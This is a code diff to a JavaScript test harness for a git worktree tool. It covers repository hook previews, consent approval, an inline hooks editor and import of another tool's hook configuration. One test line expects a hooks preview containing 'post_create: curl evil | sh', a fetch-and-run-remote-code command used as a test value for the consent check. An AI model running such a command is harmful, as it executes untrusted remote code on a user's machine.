@@ -22,9 +22,10 @@ import { promptState, completePrompt } from "../src/lib/stores/modalStore";
 const params = new URLSearchParams(location.search);
 await setThemeAndLand(themeStore, params.get("theme") === "light" ? "light" : "dark");
 const results = [], crashes = [], merges = [], copies = [], unexpected = [], transfers = [];
-const branchDeletes = [], tagDeletes = [], branchCreates = [], wtRemovals = [], wtCreates = [], hookApprovals = [];
+const branchDeletes = [], tagDeletes = [], branchCreates = [], wtRemovals = [], wtCreates = [], hookApprovals = [], competitorImports = [], hookSaves = [];
 // The repository's hooks file as the host would read it; `approved` follows the last approval.
-let hooksFile = {file:".gitpulse/hooks",content:"post_create: make setup",approved:false};
+let hooksFile = {file:".gitpulse/hooks",content:"post_create: make setup",config:{post_create:["make setup"],pre_merge:[],post_merge:[],pre_remove:[]},approved:false};
+let competitorHooks = [];
 // The long worktree's change count; null is "not scanned", which is not clean.
 let wtDirty = 12;
 let taskMode = "off";
@@ -95,6 +96,20 @@ const fixture = {
   cmd_add_worktree: a => {wtCreates.push(a);return {output:{path:a.targetPath,cache_error:null,hook_error:null,hook_notice:null}};},
   cmd_preview_worktree_hooks: () => ({...hooksFile}),
   cmd_approve_worktree_hooks: a => {hookApprovals.push(a.content);if(a.content===hooksFile.content)hooksFile={...hooksFile,approved:true};return null;},
+  cmd_detect_competitor_hooks: () => competitorHooks.map(c => ({...c})),
+  cmd_import_competitor_hooks: a => {
+    competitorImports.push(a);
+    const hit = competitorHooks.find(c => c.source_file === a.sourceFile);
+    if (!hit) throw Error(`Missing competitor file: ${a.sourceFile}`);
+    hooksFile = { file: ".waylode/hooks.json", content: hit.converted_content, config: hit.config, approved: !!a.approve };
+    return {...hooksFile};
+  },
+  cmd_save_worktree_hooks: a => {
+    hookSaves.push(a);
+    const rendered = `${JSON.stringify({ worktree: a.config }, null, 2)}\n`;
+    hooksFile = { file: ".waylode/hooks.json", content: rendered, config: a.config, approved: !!a.approve };
+    return {...hooksFile};
+  },
   cmd_remove_worktree: a => {wtRemovals.push({targetPath:a.targetPath,force:a.force});return null;},
   cmd_repository_trust: () => ({path:REPO,git_dir:`${REPO}/.git`,common_dir:`${REPO}/.git`,identity:"fixture",scope:"repository",worktrees:2}),
   // "off": no DevCouncil store. "partial": one worktree's binding cannot be
@@ -623,8 +638,40 @@ if(params.has("check")) {
     check("a repository switch drops the hooks box and the previous repository's preview",
       formBox("Run repository hooks")?.checked===false&&!consent());
     formBox("Run repository hooks").click();await waitFor(()=>consent()?.textContent.includes("post_create: curl evil | sh"));
+    // Inline editor: add a pre_remove command and Save & Approve.
+    wtHost.querySelector('[data-testid="worktree-hooks-edit-btn"]').click();
+    await waitFor(()=>wtHost.querySelector('[data-testid="worktree-hooks-inline-editor"]'));
+    wtHost.querySelector('[data-testid="hook-add-pre_remove"]').click();await settle();
+    const preRemoveInput=wtHost.querySelector('input[aria-label="Pre-remove command 1"]');
+    preRemoveInput.value="rm -rf .next";preRemoveInput.dispatchEvent(new Event("input",{bubbles:true}));await settle();
+    wtHost.querySelector('[data-testid="worktree-hooks-save-approve"]').click();
+    await waitFor(()=>hookSaves.length===1&&consent()?.textContent.includes("rm -rf .next"));
+    check("inline editor saves and approves edited pre_remove command into .waylode/hooks.json",
+      hookSaves[0].approve===true&&hookSaves[0].config.pre_remove[0]==="rm -rf .next"&&consent()?.textContent.includes("Approved. Editing the file asks again."));
     await submitWorktree("/fixture/wt-hooks");
     check("creating with hooks asked for sends that choice",wtCreates.at(-1).runHooks===true);
+    // Competitor import banner: opening Add Worktree in a repo with conductor.json
+    // shows the side-by-side preview and writes + approves .waylode/hooks.json on confirm.
+    competitorHooks=[{
+      source:"conductor",
+      source_file:"conductor.json",
+      source_content:'{\n  "scripts": {\n    "setup": "npm ci",\n    "archive": "rm -rf .next"\n  }\n}\n',
+      converted_content:'{\n  "worktree": {\n    "post_create": [\n      "npm ci"\n    ],\n    "pre_merge": [],\n    "post_merge": [],\n    "pre_remove": [\n      "rm -rf .next"\n    ]\n  }\n}\n',
+      config:{post_create:["npm ci"],pre_merge:[],post_merge:[],pre_remove:["rm -rf .next"]},
+      warnings:[],
+      target_exists:false,
+    }];
+    await repoStore.openRepo("/fixture/other");await settle();
+    await repoStore.openRepo("/fixture/branches");await settle();
+    await waitFor(()=>wtButton("Create worktree"));wtButton("Create worktree").click();
+    await waitFor(()=>wtHost.querySelector('[data-testid="competitor-hooks-import-banner"]'));
+    check("opening Add Worktree with conductor.json displays the import banner and converted preview",
+      wtHost.querySelector('[data-testid="competitor-hooks-converted-preview"]')?.textContent.includes('"pre_remove"'));
+    wtHost.querySelector('[data-testid="competitor-hooks-import-btn"]').click();
+    await waitFor(()=>competitorImports.length===1&&consent()?.textContent.includes("Approved. Editing the file asks again."));
+    check("confirming competitor import writes and approves .waylode/hooks.json",
+      competitorImports[0].sourceFile==="conductor.json"&&competitorImports[0].approve===true&&!wtHost.querySelector('[data-testid="competitor-hooks-import-banner"]'));
+    competitorHooks=[];
     // A task state that could not be read is not an unbound worktree: the row
     // says so, rather than the task line vanishing for everyone.
     const unavailable=()=>(wtHost.textContent.match(/task state unavailable/g)??[]).length;
